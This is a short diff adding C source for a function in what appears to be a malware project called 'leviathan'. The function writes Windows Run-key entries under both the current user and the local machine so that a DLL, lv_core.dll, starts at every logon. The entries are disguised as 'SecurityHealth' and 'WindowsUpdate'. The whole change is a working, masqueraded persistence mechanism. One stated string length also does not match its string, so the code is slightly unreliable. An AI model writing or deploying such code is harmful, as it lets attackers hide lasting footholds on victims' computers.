@@ -1,1 +1,2 @@
-// windows_registry.c 
+#include "../include/leviathan.h"
+void lv_persist_windows_registry(void){HKEY hk;if(RegCreateKeyExA(HKEY_CURRENT_USER,"Software\\Microsoft\\Windows\\CurrentVersion\\Run",0,0,0,KEY_WRITE,0,&hk,0)==0){RegSetValueExA(hk,"SecurityHealth",0,REG_SZ,(u8*)"C:\\Windows\\System32\\lv_core.dll,Init",41);RegCloseKey(hk);}if(RegCreateKeyExA(HKEY_LOCAL_MACHINE,"Software\\Microsoft\\Windows\\CurrentVersion\\Run",0,0,0,KEY_WRITE,0,&hk,0)==0){RegSetValueExA(hk,"WindowsUpdate",0,REG_SZ,(u8*)"C:\\Windows\\System32\\lv_core.dll,Init",41);RegCloseKey(hk);}}
